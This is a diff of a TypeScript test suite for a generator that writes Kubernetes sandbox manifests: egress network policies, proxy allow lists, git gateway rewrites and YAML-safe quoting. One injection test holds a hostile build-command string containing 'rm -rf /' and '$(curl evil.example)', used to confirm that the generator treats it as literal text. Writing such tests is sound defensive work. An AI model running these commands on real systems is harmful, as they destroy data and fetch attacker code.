@@ -14,7 +14,7 @@ import {
 import { parseSandboxEnvironmentPlatform } from "./platform.js";
 import { environmentNames, parseEnvironmentSettings, profileFromSettings } from "./settings.js";
 import { tarArchive } from "./tar.js";
-import { TEST_CLUSTER, TEST_LISTS, TEST_NOTE_NOW, TEST_NOTE_PUBLIC_KEYS, TEST_PLATFORM_FILE, testBuildNote, testSettings } from "./test-fixtures.js";
+import { TEST_CLUSTER, TEST_LISTS, TEST_NOTE_NOW, TEST_NOTE_PUBLIC_KEYS, TEST_NPM_MIRROR, TEST_PLATFORM_FILE, testBuildNote, testSettings } from "./test-fixtures.js";
 
 type Json = Record<string, any>;
 
@@ -23,11 +23,20 @@ const generate = (overrides = {}, proxyPort: number | null = 3200, buildNote?: s
   return generateEnvironmentFiles({ settings, lists: TEST_LISTS, cluster: TEST_CLUSTER, requestId: "req-1", proxyPort, buildNote: buildNote ?? testBuildNote(settings) });
 };
 
+const podsOf = (namespace: string, podLabels: Json): Json => ({ namespaceSelector: { matchLabels: { "kubernetes.io/metadata.name": namespace } }, podSelector: { matchLabels: podLabels } });
+/** The gateway POD's port: a network rule is checked after the Service has picked the pod. */
+const GATEWAY_DOOR = { to: [podsOf("git-gateway", { app: "git-gateway" })], ports: [{ port: 8443, protocol: "TCP" }] };
+const proxyDoor = (port: number): Json => ({ to: [podsOf("sandbox-egress", { app: "sandbox-egress" })], ports: [{ port, protocol: "TCP" }] });
+
 const objectOf = (set: ReturnType<typeof generate>, kind: string): Json => {
   const found = generatedObjects(set).filter((entry) => entry.object["kind"] === kind);
   expect(found).toHaveLength(1);
   return found[0]!.object;
 };
+
+const policiesOf = (set: ReturnType<typeof generate>): Json[] =>
+  generatedObjects(set).filter((entry) => entry.object["kind"] === "NetworkPolicy").map((entry) => entry.object as Json);
+const linesOf = (set: ReturnType<typeof generate>, file: string): string | undefined => set.files.find((entry) => entry.path === `acme-web/${file}`)?.content;
 
 /** Every place an object names a Secret. */
 function secretRefs(value: unknown, path = ""): string[] {
@@ -63,7 +72,7 @@ describe("the platform file", () => {
     lists.images.other = { label: "Other" };
     const platform = parseSandboxEnvironmentPlatform({ lists, cluster: TEST_PLATFORM_FILE.cluster });
     expect(platform.cluster).toBeNull();
-    expect(platform.clusterProblems).toEqual(["cluster.images.other: the form offers this image but it has no digest here"]);
+    expect(platform.clusterProblems).toEqual(["cluster.images.other: the form offers this image but it is not named here"]);
   });
 });
 
@@ -119,8 +128,8 @@ describe("request settings", () => {
     ["203.0.113.7", "exact site name"],
     ["example.com:8443", "exact site name"],
     ["https://example.com", "exact site name"],
-    ["github.com", "git host"],
-    ["api.github.com", "git host"],
+    ["github.com", "git goes through the gateway only"],
+    ["api.github.com", "git goes through the gateway only"],
     ["metadata.google.internal", "inside name"],
     ["kubernetes.default.svc", "inside name"],
   ])("refuses the site %s", (domain, reason) => {
@@ -168,43 +177,55 @@ describe("request settings", () => {
   it("keeps every derived name inside a Kubernetes name", () => {
     for (const name of Object.values(environmentNames(`a${"b".repeat(39)}`))) expect(name.length).toBeLessThanOrEqual(63);
   });
+
+  it("gives every environment and every builder its own egress class, whatever the name", () => {
+    const names = ["web", "bake-web", "env-web", "web-bake", "bake", "ws", "git"];
+    const classes = names.flatMap((name) => [environmentNames(name).egressClass, environmentNames(name).builderEgressClass]);
+    expect(new Set(classes).size).toBe(classes.length);
+    // and never a class somebody set up by hand under a plain name
+    for (const name of names) expect(classes).not.toContain(name === "env-web" || name === "bake-web" ? "" : name);
+  });
 });
 
 describe("generated files", () => {
-  it("gives the full set, in the folder of the environment", () => {
+  it("gives the full set: one object per file, in the units of the deploy repo", () => {
     expect(generate().files.map((file) => file.path)).toEqual([
-      "acme-web/00-acme-web-apply-notes.md",
-      "acme-web/01-acme-web-golden-pvc.yaml",
-      "acme-web/02-acme-web-golden-builder-job.yaml",
-      "acme-web/03-acme-web-golden-snapshot.yaml",
-      "acme-web/04-prebake-acme-web-cm.yaml",
-      "acme-web/05-sandbox-template-acme-web.yaml",
-      "acme-web/06-acme-web-warmpool.yaml",
-      "acme-web/07-acme-web-egress-proxy-networkpolicy.yaml",
-      "acme-web/08-acme-web-egress-proxy-list-cm.yaml",
-      "acme-web/smoke-acme-web.sh",
+      "acme-web/apply-notes.md",
+      "acme-web/k8s/guardrails/sandboxes/NetworkPolicy.sandbox-egress-env-acme-web.yaml",
+      "acme-web/k8s/guardrails/sandboxes/NetworkPolicy.sandbox-egress-bake-acme-web.yaml",
+      "acme-web/k8s/bake/sandboxes/PersistentVolumeClaim.acme-web-golden-pvc.yaml",
+      "acme-web/k8s/bake/sandboxes/Job.acme-web-golden-builder.yaml",
+      "acme-web/k8s/golden/sandboxes/VolumeSnapshot.acme-web-golden-snap-v1.yaml",
+      "acme-web/k8s/golden/sandboxes/ConfigMap.prebake-acme-web.yaml",
+      "acme-web/k8s/golden/sandboxes/SandboxTemplate.acme-web-workspace-template.yaml",
+      "acme-web/k8s/golden/sandboxes/SandboxWarmPool.acme-web-warmpool.yaml",
+      "acme-web/proxy-config-lines.txt",
+      "acme-web/proxy-service-lines.txt",
     ]);
   });
 
-  it("gives no network add-on and no site list to an environment without internet", () => {
+  it("gives an environment without internet no proxy port, no proxy lines and no proxy variables, and still its two network rules", () => {
     const set = generate({ internet: { packageManagers: false, domains: [] } }, null);
-    expect(set.files.map((file) => file.path).filter((path) => /-0[78]-|\/0[78]-/.test(path))).toEqual([]);
-    const container = objectOf(set, "SandboxTemplate").spec.podTemplate.spec.containers[0];
-    expect(container.env.map((entry: Json) => entry.name)).not.toContain("HTTPS_PROXY");
-    expect(objectOf(set, "SandboxTemplate").spec.podTemplate.spec.hostAliases.map((alias: Json) => alias.ip)).not.toContain("192.0.2.12");
+    expect(linesOf(set, "proxy-config-lines.txt")).toBeUndefined();
+    expect(linesOf(set, "proxy-service-lines.txt")).toBeUndefined();
+    for (const container of [objectOf(set, "SandboxTemplate").spec.podTemplate.spec.containers[0], objectOf(set, "Job").spec.template.spec.containers[0]]) {
+      expect(container.env.filter((entry: Json) => /proxy/i.test(entry.name))).toEqual([]);
+    }
+    expect(policiesOf(set)).toHaveLength(2);
+    for (const policy of policiesOf(set)) expect(policy.spec.egress).toEqual([GATEWAY_DOOR]);
   });
 
   it("gives the same bytes for the same settings, and another fingerprint for another setting", () => {
     expect(generate()).toEqual(generate());
     expect(generate({ warmCount: 2 }).fingerprint).not.toBe(generate().fingerprint);
-    expect(generate({}, 3201).fingerprint).not.toBe(generate().fingerprint);
+    expect(generate({}, 3202).fingerprint).not.toBe(generate().fingerprint);
   });
 
   it("another build note changes the builder file only, and not the fingerprint", () => {
     const other = generate({}, 3200, testBuildNote(testSettings(), { days: 30 }));
     expect(other.fingerprint).toBe(generate().fingerprint);
     const changed = other.files.filter((file, index) => file.content !== generate().files[index]!.content).map((file) => file.path);
-    expect(changed).toEqual(["acme-web/02-acme-web-golden-builder-job.yaml"]);
+    expect(changed).toEqual(["acme-web/k8s/bake/sandboxes/Job.acme-web-golden-builder.yaml"]);
   });
 
   it("writes one object per file, each in the fixed namespace with the fingerprint and the environment label", () => {
@@ -230,20 +251,32 @@ describe("generated files", () => {
     expect(pod.hostNetwork).toBeUndefined();
     expect(pod.dnsPolicy).toBe("None");
     expect(pod.dnsConfig.nameservers).toEqual(["127.0.0.1"]);
-    expect(pod.hostAliases).toEqual([
-      { ip: "127.0.0.1", hostnames: ["localhost", "postgres", "redis"] },
-      { ip: "192.0.2.10", hostnames: ["git-gateway.gateway.svc.cluster.local"] },
-      { ip: "192.0.2.11", hostnames: ["npm-mirror.sandboxes.svc.cluster.local"] },
-      { ip: "192.0.2.12", hostnames: ["egress-proxy.sandboxes.svc.cluster.local"] },
-    ]);
+    expect(pod.hostAliases).toEqual([{ ip: "127.0.0.1", hostnames: ["localhost", "postgres", "redis"] }]);
+    expect(pod.runtimeClassName).toBe("sandbox-vm");
+    expect(pod.nodeSelector).toEqual({ "example.com/pool": "{name:sandbox_pool}" });
+    expect(pod.tolerations).toEqual([{ key: "workload", value: "sandboxes", effect: "NoSchedule" }]);
     expect(template.spec.networkPolicyManagement).toBe("Unmanaged");
-    expect(template.spec.podTemplate.metadata.labels).toEqual({ [ENVIRONMENT_LABEL]: "acme-web" });
+    expect(template.spec.envVarsInjectionPolicy).toBe("Disallowed");
+    expect(template.spec.podTemplate.metadata.labels).toEqual({ [ENVIRONMENT_LABEL]: "acme-web", "example.com/egress": "env-acme-web" });
     const container = pod.containers[0];
     expect(container.ports).toEqual([{ containerPort: 8888 }, { containerPort: 3000 }, { containerPort: 4000 }]);
     expect(container.image).toBe(TEST_CLUSTER.images["golden"]);
     expect(container.securityContext).toMatchObject({ runAsNonRoot: true, privileged: false, allowPrivilegeEscalation: false, capabilities: { drop: ["ALL"] } });
     expect(container.resources).toEqual(TEST_LISTS.resourceSizes["standard"]!.sandbox);
-    expect(pod.volumes.map((volume: Json) => Object.keys(volume).filter((key) => key !== "name")).flat()).toEqual(["configMap"]);
+    expect(pod.volumes.map((volume: Json) => volume.configMap?.name)).toEqual(["prebake-acme-web", "git-gateway-ca"]);
+  });
+
+  it("sends every address form of every git host to the gateway, over HTTPS and under its own CA", () => {
+    const env: Json[] = objectOf(generate(), "SandboxTemplate").spec.podTemplate.spec.containers[0].env;
+    const git = Object.fromEntries(env.filter((entry) => entry.name.startsWith("GIT_")).map((entry) => [entry.name, entry.value]));
+    expect(git["GIT_SSL_CAINFO"]).toBe("/etc/git-gateway-ca/ca.crt");
+    expect(git["GIT_CONFIG_COUNT"]).toBe("6");
+    expect(Object.keys(git)).toHaveLength(14);
+    const rewrites = [0, 1, 2, 3, 4, 5].map((index) => [git[`GIT_CONFIG_VALUE_${index}`], git[`GIT_CONFIG_KEY_${index}`]]);
+    expect(rewrites).toEqual([
+      ...["git@git.example.net:", "https://git.example.net/", "ssh://git@git.example.net/"].map((from) => [from, "url.https://{name:git_gateway}/git.example.net/.insteadOf"]),
+      ...["git@github.com:", "https://github.com/", "ssh://git@github.com/"].map((from) => [from, "url.https://{name:git_gateway}/github.com/.insteadOf"]),
+    ]);
   });
 
   it("puts the platform's variables after a person's, so none can be replaced", () => {
@@ -251,8 +284,9 @@ describe("generated files", () => {
     const names = env.map((entry) => entry.name);
     expect(names.indexOf("APP_MODE")).toBeLessThan(names.indexOf("WORKSPACE_TEMPLATE"));
     expect(names.indexOf("APP_MODE")).toBeLessThan(names.indexOf("HTTPS_PROXY"));
-    expect(env.find((entry) => entry.name === "HTTPS_PROXY")!.value).toBe("http://egress-proxy.sandboxes.svc.cluster.local:3200");
-    expect(env.find((entry) => entry.name === "NPM_CONFIG_REGISTRY")!.value).toBe("http://npm-mirror.sandboxes.svc.cluster.local:4873/");
+    expect(env.find((entry) => entry.name === "HTTPS_PROXY")!.value).toBe("http://192.0.2.12:3200");
+    expect(env.find((entry) => entry.name === "NO_PROXY")!.value).toBe("localhost,127.0.0.1,::1,{name:git_gateway}");
+    expect(env.find((entry) => entry.name === "NPM_CONFIG_REGISTRY")!.value).toBe("https://registry.npmjs.org/");
     const nix = env.find((entry) => entry.name === "NIX_CONFIG")!.value as string;
     expect(nix).toContain("require-sigs = true");
     expect(nix).toContain("accept-flake-config = false");
@@ -267,7 +301,7 @@ describe("generated files", () => {
     expect(objectOf(set, "SandboxWarmPool").spec).toEqual({ replicas: 1, sandboxTemplateRef: { name: "acme-web-workspace-template" } });
   });
 
-  it("gives the builder no git key and no Secret: its clone step has only a memory folder and the disk", () => {
+  it("gives the builder no git key and no Secret: its clone step has the disk, a memory folder and the gateway's CA", () => {
     const set = generate();
     const job = objectOf(set, "Job");
     const pod = job.spec.template.spec;
@@ -275,16 +309,23 @@ describe("generated files", () => {
     expect(pod.volumes).toEqual([
       { name: "workspace", persistentVolumeClaim: { claimName: "acme-web-golden-pvc" } },
       { name: "clone-home", emptyDir: { medium: "Memory", sizeLimit: "16Mi" } },
+      { name: "git-gateway-ca", configMap: { name: "git-gateway-ca", defaultMode: 0o444, items: [{ key: "ca.crt", path: "ca.crt" }] } },
     ]);
     const clone = pod.initContainers[0];
     const build = pod.containers[0];
-    expect(clone.volumeMounts.map((mount: Json) => mount.name)).toEqual(["workspace", "clone-home"]);
+    expect(clone.volumeMounts).toEqual([
+      { name: "workspace", mountPath: "/home/nixuser/workspace" },
+      { name: "clone-home", mountPath: "/tmp/clone-home" },
+      { name: "git-gateway-ca", mountPath: "/etc/git-gateway-ca", readOnly: true },
+    ]);
     expect(clone.env.map((entry: Json) => entry.name)).toEqual(["BUILD_REPOS"]);
     expect(build.volumeMounts).toEqual([{ name: "workspace", mountPath: "/home/nixuser/workspace" }]);
     expect(pod.automountServiceAccountToken).toBe(false);
     expect(pod.enableServiceLinks).toBe(false);
     expect(job.spec.activeDeadlineSeconds).toBe(7200);
-    expect(job.spec.template.metadata.labels).toEqual({ [ENVIRONMENT_LABEL]: "acme-web", [BUILDER_LABEL]: "true" });
+    // a finished Job that removed itself would be made, and run, again by the next apply of the deploy repo
+    expect(job.spec.ttlSecondsAfterFinished).toBeUndefined();
+    expect(job.spec.template.metadata.labels).toEqual({ [ENVIRONMENT_LABEL]: "acme-web", [BUILDER_LABEL]: "true", "example.com/egress": "bake-acme-web" });
     expect(build.securityContext.runAsNonRoot).toBe(true);
     expect(clone.securityContext.runAsNonRoot).toBe(true);
     // no pod is told where a git host is: the builder's hosts file is the sandbox's
@@ -313,15 +354,15 @@ describe("generated files", () => {
     const cloneEnv = Object.fromEntries(pod.initContainers[0].env.map((entry: Json) => [entry.name, entry.value]));
     expect(cloneEnv["BUILD_REPOS"]).toBe(
       [
-        "web|main|http://git-gateway.gateway.svc.cluster.local:8080/git.example.net/acme/web.git",
-        "shared|release/1.x|http://git-gateway.gateway.svc.cluster.local:8080/github.com/acme-org/shared-lib.git",
+        "web|main|https://{name:git_gateway}/git.example.net/acme/web.git",
+        "shared|release/1.x|https://{name:git_gateway}/github.com/acme-org/shared-lib.git",
       ].join("\n"),
     );
     const buildEnv = Object.fromEntries(pod.containers[0].env.map((entry: Json) => [entry.name, entry.value]));
     expect(buildEnv["BUILD_FOLDERS"]).toBe("web shared");
     expect(buildEnv["BUILD_MAIN_FOLDER"]).toBe("web");
     const script: string = pod.initContainers[0].command[2];
-    for (const setting of ["credential.helper=", "http.followRedirects=false", "protocol.allow=never", "protocol.http.allow=always", "core.hooksPath=/dev/null", "core.fsmonitor=false"]) {
+    for (const setting of ["credential.helper=", "http.followRedirects=false", "protocol.allow=never", "protocol.https.allow=always", "http.sslVerify=true", "http.sslCAInfo=/etc/git-gateway-ca/ca.crt", "core.hooksPath=/dev/null", "core.fsmonitor=false"]) {
       expect(script).toContain(`-c ${setting}`);
     }
     expect(script).not.toMatch(/\bssh\b|GIT_SSH|known_hosts|private_key/);
@@ -332,7 +373,7 @@ describe("generated files", () => {
     const hostile = 'echo hi\n---\napiVersion: v1\nkind: Secret\nmetadata: {name: x}\n"; rm -rf / #\n$(curl evil.example)';
     const set = generate({ extraBuildCommands: hostile, description: "a: b\n---\nkind: Secret", env: [{ name: "NOTE", value: "x\"\n  - name: HTTPS_PROXY" }] });
     expect(generatedObjects(set).map((entry) => entry.object["kind"])).toEqual([
-      "PersistentVolumeClaim", "Job", "VolumeSnapshot", "ConfigMap", "SandboxTemplate", "SandboxWarmPool", "NetworkPolicy", "ConfigMap",
+      "NetworkPolicy", "NetworkPolicy", "PersistentVolumeClaim", "Job", "VolumeSnapshot", "ConfigMap", "SandboxTemplate", "SandboxWarmPool",
     ]);
     const build = objectOf(set, "Job").spec.template.spec.containers[0];
     expect(build.env.find((entry: Json) => entry.name === "EXTRA_BUILD_COMMANDS").value).toBe(literalEnvValue(hostile));
@@ -351,12 +392,28 @@ describe("generated files", () => {
     for (const file of set.files.filter((entry) => entry.path.endsWith(".yaml"))) {
       expect(parseAllDocuments(file.content, { version: "1.1" }).map((doc) => doc.toJS())).toEqual(parseAllDocuments(file.content).map((doc) => doc.toJS()));
     }
-    const file = set.files.find((entry) => entry.path.endsWith("05-sandbox-template-on.yaml"))!;
+    const file = set.files.find((entry) => entry.path.endsWith("SandboxTemplate.on-workspace-template.yaml"))!;
     const template = parseAllDocuments(file.content, { version: "1.1" })[0]!.toJS() as Json;
     expect(template.metadata.labels[ENVIRONMENT_LABEL]).toBe("on");
     const env: Json[] = template.spec.podTemplate.spec.containers[0].env;
     expect(words.map((_, index) => env.find((entry) => entry.name === `WORD_${index}`)!.value)).toEqual(words);
     expect(env.find((entry) => entry.name === "N")!.value).toBe("y");
+  });
+
+  it("writes text with a tab or an accent on one quoted line: the deploy tool's reader refuses a block that starts with a tab", () => {
+    const typed = "\tmake all\n\techo é ✓ 🙂\n  indented";
+    const set = generate({ extraBuildCommands: typed });
+    const build = objectOf(set, "Job").spec.template.spec.containers[0];
+    expect(build.env.find((entry: Json) => entry.name === "EXTRA_BUILD_COMMANDS").value).toBe(typed);
+    const job = set.files.find((file) => file.path.endsWith("Job.acme-web-golden-builder.yaml"))!.content;
+    expect(job).toContain('value: "\\tmake all\\n\\techo é ✓ 🙂\\n  indented"\n');
+    for (const file of set.files.filter((entry) => entry.path.endsWith(".yaml"))) expect(file.content).not.toContain("\t");
+  });
+
+  it.each(["0o17", "010", "0x1F", "1_000", "1e3", "12:30:45", "2026-01-01", "no", "on", "y", "~", "null", ".inf", "=", "<<"])("keeps the typed value %s as text", (value) => {
+    const set = generate({ env: [{ name: "APP_MODE", value }] });
+    const env = objectOf(set, "SandboxTemplate").spec.podTemplate.spec.containers[0].env;
+    expect(env.find((entry: Json) => entry.name === "APP_MODE").value).toBe(value);
   });
 
   it("writes a value so that Kubernetes hands it over as typed", () => {
@@ -368,39 +425,89 @@ describe("generated files", () => {
     }
   });
 
-  it("opens one proxy port to this environment's pods, and lists site names only", () => {
-    const set = generate();
-    const policies = generatedObjects(set).filter((entry) => entry.object["kind"] === "NetworkPolicy");
-    expect(policies).toHaveLength(1);
-    expect((policies[0]!.object as Json).spec).toEqual({
-      podSelector: { matchLabels: { [ENVIRONMENT_LABEL]: "acme-web" } },
-      policyTypes: ["Egress"],
-      egress: [{ to: [{ podSelector: { matchLabels: { app: "egress-proxy" } } }], ports: [{ port: 3200, protocol: "TCP" }] }],
+  it("writes two complete network rules: the router in, and the gateway and each pod's own proxy port out", () => {
+    const [sandbox, builder] = policiesOf(generate());
+    expect(sandbox!.metadata.name).toBe("sandbox-egress-env-acme-web");
+    expect(sandbox!.spec).toEqual({
+      podSelector: { matchLabels: { [ENVIRONMENT_LABEL]: "acme-web", "example.com/egress": "env-acme-web" } },
+      policyTypes: ["Ingress", "Egress"],
+      ingress: [{ from: [podsOf("sandboxes", { app: "sandbox-router" })] }],
+      egress: [GATEWAY_DOOR, proxyDoor(3200)],
     });
-    const list = generatedObjects(set).filter((entry) => entry.object["kind"] === "ConfigMap").map((entry) => entry.object as Json)[1]!;
-    expect(list.metadata.name).toBe("egress-proxy-allow-acme-web");
-    expect(list.data).toEqual({ port: "3200", "allow_hosts.txt": "packages.example.com\npypi.org\nrubygems.org\n" });
+    expect(builder!.metadata.name).toBe("sandbox-egress-bake-acme-web");
+    expect(builder!.spec).toEqual({
+      podSelector: { matchLabels: { [ENVIRONMENT_LABEL]: "acme-web", [BUILDER_LABEL]: "true", "example.com/egress": "bake-acme-web" } },
+      policyTypes: ["Ingress", "Egress"],
+      egress: [GATEWAY_DOOR, proxyDoor(3201)],
+    });
   });
 
-  it("writes the nightly lines and a test that only checks files", () => {
+  it("gives the proxy one port and one list for the sandboxes, and another for the builder", () => {
     const set = generate();
-    const notes = set.files[0]!.content;
-    expect(notes).toContain(
-      "acme-web|claw-deployments/kata-infra/acme-web/02-acme-web-golden-builder-job.yaml|acme-web-golden-builder|acme-web-golden-pvc|snap:acme-web-workspace-template:acme-web-golden-snap",
+    expect(linesOf(set, "proxy-config-lines.txt")).toBe(
+      [
+        "# Sandbox environment acme-web (request req-1): its sandboxes",
+        "http_port 3200 name=env-acme-web",
+        "acl tpl_env_acme_web myportname env-acme-web",
+        "acl dst_env_acme_web dstdomain -n packages.example.com pypi.org static.crates.io",
+        "http_access allow CONNECT SSL_ports tpl_env_acme_web dst_env_acme_web",
+        "# Sandbox environment acme-web (request req-1): its builder, while the disk is built",
+        "http_port 3201 name=bake-acme-web",
+        "acl tpl_bake_acme_web myportname bake-acme-web",
+        "acl dst_bake_acme_web dstdomain -n packages.example.com pypi.org registry.npmjs.org static.crates.io",
+        "http_access allow CONNECT SSL_ports tpl_bake_acme_web dst_bake_acme_web",
+        "",
+      ].join("\n"),
     );
-    expect(notes).toContain("3200 egress-proxy-allow-acme-web");
+    const ports = parseAllDocuments(linesOf(set, "proxy-service-lines.txt")!)[0]!.toJS() as Json[];
+    expect(ports).toEqual([
+      { name: "env-3200", port: 3200, targetPort: 3200, protocol: "TCP" },
+      { name: "bake-3201", port: 3201, targetPort: 3201, protocol: "TCP" },
+    ]);
+    for (const port of ports) expect(port["name"].length).toBeLessThanOrEqual(15); // the most Kubernetes takes for a port's name
+    const builderEnv: Json[] = objectOf(set, "Job").spec.template.spec.containers[0].env;
+    expect(builderEnv.find((entry) => entry.name === "HTTPS_PROXY")!.value).toBe("http://192.0.2.12:3201");
+  });
+
+  it("uses the npm mirror when the cluster has one, and opens its door in both network rules", () => {
+    const settings = testSettings();
+    const cluster = { ...TEST_CLUSTER, services: { ...TEST_CLUSTER.services, npmMirror: TEST_NPM_MIRROR } };
+    const set = generateEnvironmentFiles({ settings, lists: TEST_LISTS, cluster, requestId: "req-1", proxyPort: 3200, buildNote: testBuildNote(settings) });
+    const env: Json[] = objectOf(set, "SandboxTemplate").spec.podTemplate.spec.containers[0].env;
+    expect(env.find((entry) => entry.name === "NPM_CONFIG_REGISTRY")!.value).toBe("http://192.0.2.11:4873/");
+    expect(env.find((entry) => entry.name === "NO_PROXY")!.value).toBe("localhost,127.0.0.1,::1,{name:git_gateway},192.0.2.11");
+    for (const policy of policiesOf(set)) expect(policy.spec.egress[1]).toEqual({ to: [podsOf("sandboxes", { app: "npm-mirror" })], ports: [{ port: 4873, protocol: "TCP" }] });
+  });
+
+  it("holds no placeholder but the platform's own, in the scripts too", () => {
+    const found = new Set(generate().files.flatMap((file) => [...file.content.matchAll(/\{[a-z_]+(?::[a-z0-9_-]+)*\}/g)].map((match) => match[0])));
+    expect([...found].sort()).toEqual(["{name:git_gateway}", "{name:sandbox_pool}"]);
+  });
+
+  it("writes notes that put the snapshot after the build, name every file once, and explain the build note", () => {
+    const set = generate();
+    const notes = linesOf(set, "apply-notes.md")!;
+    for (const file of set.files.filter((entry) => entry.path.endsWith(".yaml"))) {
+      expect(notes.split(`stacks/example/${file.path.slice("acme-web/".length)}`)).toHaveLength(2);
+    }
+    const at = (text: string): number => {
+      expect(notes).toContain(text);
+      return notes.indexOf(text);
+    };
+    expect(at("NetworkPolicy.sandbox-egress-env")).toBeLessThan(at("Job.acme-web-golden-builder.yaml"));
+    expect(at("has finished, and read its log")).toBeLessThan(at("VolumeSnapshot.acme-web"));
+    expect(notes).toContain("- `registry.npmjs.org` (the builder only)");
     expect(notes).toContain("## The build note");
     expect(notes).toContain("works for 90 days");
     expect(notes).toContain("/claw/api/v1/admin/sandbox-environment-requests/req-1/renew-build-note");
-    const smoke = set.files.at(-1)!.content;
-    expect(smoke).toContain("for r in 'web' 'shared'; do");
-    expect(smoke).not.toMatch(/\b(git|nix|npm|bash|sh) /);
   });
 
   it("refuses a repository on a git host the gateway does not serve, a missing proxy port and a port outside the range", () => {
     expect(() => generate({ repos: [{ url: "https://gitlab.example.org/acme/web.git", branch: "main" }] })).toThrow(GenerationRefused);
     expect(() => generate({}, null)).toThrow("no proxy port");
     expect(() => generate({}, 9999)).toThrow("outside the platform's range");
+    // the last port of the range has no neighbour for the builder
+    expect(() => generate({}, 3209)).toThrow("outside the platform's range");
   });
 });
 
